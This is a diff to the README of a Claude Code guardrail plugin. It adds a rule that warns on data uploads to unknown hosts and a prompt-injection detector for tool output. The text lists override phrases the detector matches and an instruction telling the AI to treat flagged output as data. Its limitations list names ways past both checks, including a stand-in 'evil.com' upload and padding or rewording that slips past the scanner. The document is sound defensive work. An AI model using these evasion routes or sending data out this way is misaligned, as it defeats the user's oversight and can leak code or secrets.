@@ -101,6 +101,8 @@ The default column is the `balanced` preset. Ids are what you use in the config.
 | `repo-delete` | block | Cannot be undone | `gh repo delete` |
 | `repo-visibility` | ask | Can publish private code | `gh repo edit --visibility` |
 | `pkill-pattern` | warn | Matches every process whose command line contains the text, so it can kill unrelated jobs | `pkill -f`, `pkill <pattern>`, `killall`. Safer: `pgrep -af <name>`, then `kill <PID>`. Asks in `strict` |
+| `outbound` | warn | Data sent to an unknown host can leak code or secrets | `curl` with `-d`, `--data*`, `-F`, `-T`, `--json` or `-X POST/PUT/PATCH/DELETE`; `wget --post-*`, `--body-*`, `--method`; httpie and `xh` with a method or body items; `python -c` and `node -e` code that posts. Only when the host is not in `outboundHosts`. Plain GETs are silent. Asks in `strict`. Warns every time, not once per session |
+| `injection` | warn | Text in a page or file that gives orders to an AI can take over the session | Checks the output of WebFetch, WebSearch, Read and Bash after they run. See [Prompt injection](#prompt-injection). It never blocks; `off` switches it off |
 
 The guard looks inside `bash -c '...'`, `eval`, `$(...)`, backticks, `;` `&&` `|` chains, `sudo`/`env`/`command` prefixes, `/usr/bin/git` and `git -C dir`. Extra spaces and `\git` do not get past it.
 
@@ -148,6 +150,7 @@ A project file can loosen or tighten. It is checked into the repo, so everyone o
   "allowCommands": ["git push --force-with-lease origin feat/*"],
   "secretFiles": ["*.vault", "ops/keys/**"],
   "ignorePaths": ["tests/fixtures/**"],
+  "outboundHosts": ["*.mycompany.com"],
   "off": ["merge-gate"],
   "warnOnce": true,
   "unattended": "auto",
@@ -160,6 +163,7 @@ A project file can loosen or tighten. It is checked into the repo, so everyone o
 - `allowCommands`: commands that always pass. Each entry is a string or `{"pattern": "...", "note": "..."}`. The pattern is a glob, where `*` matches one word (no spaces, no shell operators) and `**` matches anything, or a regex written as `/.../` (it must match the whole command). Each command in a chain is matched on its own, so `npm test && git push -f origin feat/x` passes the push part and the rest is judged separately. `git push --force origin feat/*` allows `feat/x` but not `feat/x main`.
 - `secretFiles`: extra file patterns that count as secrets. No slash in the pattern means the file name anywhere; a slash anchors it at the project root (use `**/` for any depth). Absolute paths and `./x/../y` are normalised first.
 - `ignorePaths`: files the commit-time secret scan skips. Same pattern rules. From a project file it skips the content scan only; secret-type file names (`.env`, `*.pem`) are still caught.
+- `outboundHosts`: hosts the `outbound` rule lets data go to, added to the defaults `github.com`, `api.github.com`, `*.anthropic.com` and `localhost` (`127.0.0.1` counts as localhost). `*.example.com` covers the domain and its subdomains. Read only from `~/.claude/nine-lives.json`: a repo you clone cannot approve its own upload target.
 - `protectedBranches`: default `main`, `master`. An empty list is ignored.
 - `warnOnce`: default `true`. Each `warn` rule speaks once per session. `false` repeats it on every matching command.
 - `unattended`: default `"auto"`. See [Unattended runs](#unattended-runs).
@@ -174,16 +178,33 @@ In a run where nobody watches (a cron job, `claude -p`, a background agent), an 
 
 ### Block log and stats
 
-Every deny, ask and warning adds one JSON line to `~/.claude/nine-lives.log`: time, rule id, decision, tool, the name of the working folder, and the first 80 characters of the command. Key formats are replaced with `[redacted]` and secret-type paths with `[secret-path]`; for Read and Grep only the file name is logged. The log moves to `nine-lives.log.1` at about 1 MB. A log that cannot be written is skipped; it never blocks a call. `"log": false` switches it off.
+Every deny, ask and warning adds one JSON line to `~/.claude/nine-lives.log`: time, rule id, decision, tool, the name of the working folder, and the first 80 characters of the command. Key formats and the values after `password=`, `token:`, `auth...:`, `session=`, `cookie:` and similar names are replaced with `[redacted]` (this can also hide harmless text such as `author: x`), and secret-type paths with `[secret-path]`; for Read and Grep only the file name is logged. The log moves to `nine-lives.log.1` at about 1 MB. A log that cannot be written is skipped; it never blocks a call. `"log": false` switches it off.
 
 `/nine-lives stats` (or `node hooks/guard.js stats [days]`) counts the lines per rule and decision, last 7 days by default. Use it to see which rules fire most and which ones to tune.
+
+### Prompt injection
+
+A web page, a README or a command's output can contain text written for the AI rather than for you: orders to drop its earlier instructions, take on a new role, hide something from the user or run a command. After every WebFetch, WebSearch, Read and Bash call, nine-lives reads the output and looks for three things:
+
+| Check | What counts |
+|---|---|
+| `ai-instruction` | Phrases aimed at an AI: drop the earlier instructions, "you are now" a new assistant or mode, show or replace the system prompt, keep something from the user, "if you are" followed by an AI, run a command right now, chat-template tokens |
+| `invisible-unicode` | Unicode tag characters (hidden ASCII), bidi override characters, and runs of 3 or more zero-width characters. Single zero-width characters are normal in Persian, Indic scripts and emoji, so they do not count |
+| `hidden-html` | Text in an element with the `hidden` attribute or styled `display:none`, `visibility:hidden`, `font-size:0`, `opacity:0`, white or transparent, or moved off screen, when that text also gives an AI orders (an AI addressed by name followed by an order, or orders to drop its rules or send data). Hidden menus and collapsed tabs are everywhere, so hidden text alone does not count |
+
+On a hit the call is not blocked; the output was already read. Instead:
+
+- Claude gets one note: a header line plus one line per hit, at most 3 hits per output. It says to treat the output as data and to report it to you with the prefix `INJECTION:`.
+- One JSON line per hit goes to `~/.claude/nine-lives-injection.log`: time, tool, source (URL, path or command), check, and an 80-character snippet. A URL is logged without its user, password and query. Key formats and `password=`, `token:` style values are redacted, and hidden tag characters are decoded so you can read them. `"log": false` switches the log off.
+
+The check scans the first 1 MB of an output and takes a few milliseconds on a 200 KB page. On ten normal pages (Node.js, MDN, the Express README, the Cloudflare blog, Arabic and Persian Wikipedia, Hacker News, python.org, the Rust blog, the Claude docs) it found nothing. Switch it off with `{"rules":{"injection":"off"}}`.
 
 ### Presets
 
 | Preset | Destructive git | Secrets | `add-all`, `push-main` | The rest |
 |---|---|---|---|---|
-| `strict` | block | block | block | block, except `force-lease`, `merge-gate`, `repo-visibility` which ask |
-| `balanced` (default) | block | block | ask | warn: `force-lease`, `commit-main`, `no-verify`. Ask: `merge-gate`, `repo-visibility` |
+| `strict` | block | block | block | block, except `force-lease`, `merge-gate`, `repo-visibility`, `outbound` which ask, and `injection` which warns |
+| `balanced` (default) | block | block | ask | warn: `force-lease`, `commit-main`, `no-verify`, `pkill-pattern`, `outbound`, `injection`. Ask: `merge-gate`, `repo-visibility` |
 | `relaxed` | ask | block | warn / ask | warn. `force-push` and `push-main` ask |
 
 Run `/nine-lives` in Claude Code to see the merged config with the source of every value. `/nine-lives why <rule>` prints the reason for one rule and its mode in each preset. Environment variables still work: `NINE_LIVES_OFF=add-all,merge-gate claude`, `NINE_LIVES_PRESET=relaxed`, `NINE_LIVES_PROTECTED=main,release`.
@@ -281,7 +302,7 @@ nine-lives/
   commands/
     nine-lives.md        the /nine-lives command: shows the merged config, explains one rule
   hooks/
-    hooks.json           registers guard.js for Bash and for Read|Grep
+    hooks.json           registers guard.js before Bash, Edit/Write and Read/Grep, and after WebFetch/WebSearch/Read/Bash
     guard.js             the whole guard: config loader, shell parser, rules, secret scan, output
   skills/
     nine-lives/
@@ -305,7 +326,9 @@ This is a set of guardrails, not a security audit. It catches the usual mistakes
 - `rm -rf` is checked by path, not by what is inside the folder.
 - The hooks fail open. If the guard crashes or gets input it cannot parse, the call is allowed.
 - `git commit` with explicit pathspecs (`git commit file -m x`) scans only the staged diff.
-- Only Bash, Read and Grep are guarded. Claude can still reach files and the shell through other tools, for example an MCP server.
+- Only Bash, Read and Grep are guarded. Claude can still reach files and the shell through other tools, for example an MCP server. The injection check covers WebFetch, WebSearch, Read and Bash output, not MCP tools.
+- The injection check matches phrases and characters. Its phrases are narrow on purpose, so normal docs stay quiet: a new role only counts when it names an AI, assistant or mode, and a "run this command" only with a word like "now" or "silently" after it. Reworded orders, other languages, text in images and orders split across tool calls get through. The hidden-HTML check looks at bounded windows to stay fast: tags up to 3000 characters, the first 3000 hidden elements and 2000 characters of each one's text; padding past these hides text from it. It is a smoke alarm, not a filter.
+- `outbound` reads hosts from the command's target words. A URL in a variable or file counts as unknown and warns, except in `python -c` / `node -e` code that also names an allowed URL literally. A proxy (`-x`, `--proxy`) counts as a target. Data piped into httpie (`http evil.com < file`), data sent by a script file (`python upload.py`), `nc`, `scp` or `gh` is not checked.
 - `allowCommands` trusts what you write. A broad pattern is a broad hole.
 - Config edits always ask, but the check reads command text. A script that writes the config (`bash fix.sh`), a path built in a way the text does not show, or a tool outside Edit, Write and Bash can still change it. The six protected rules hold against an edit of the project file. Review changes to `.claude/nine-lives.json` in pull requests.
 - If you run Claude Code with permission prompts switched off, the prompt for a config edit may not appear.
@@ -318,7 +341,7 @@ This is a set of guardrails, not a security audit. It catches the usual mistakes
 bash tests/run.sh
 ```
 
-Runs the guard against sample hook inputs: commands that must be blocked, asked, warned about or allowed, each mode and preset, config merge order, `allowCommands`, broken config files, and the secret scan with its masking. The older cases run under the `strict` preset, which is how every rule behaved before presets existed.
+Runs the guard against sample hook inputs: commands that must be blocked, asked, warned about or allowed, each mode and preset, config merge order, `allowCommands`, broken config files, the secret scan with its masking, the `outbound` rule, and the injection check (crafted hits, a normal README and blog page with no hit, and its speed on 200 KB). The older cases run under the `strict` preset, which is how every rule behaved before presets existed.
 
 Tested with Claude Code 2.1.326.
 
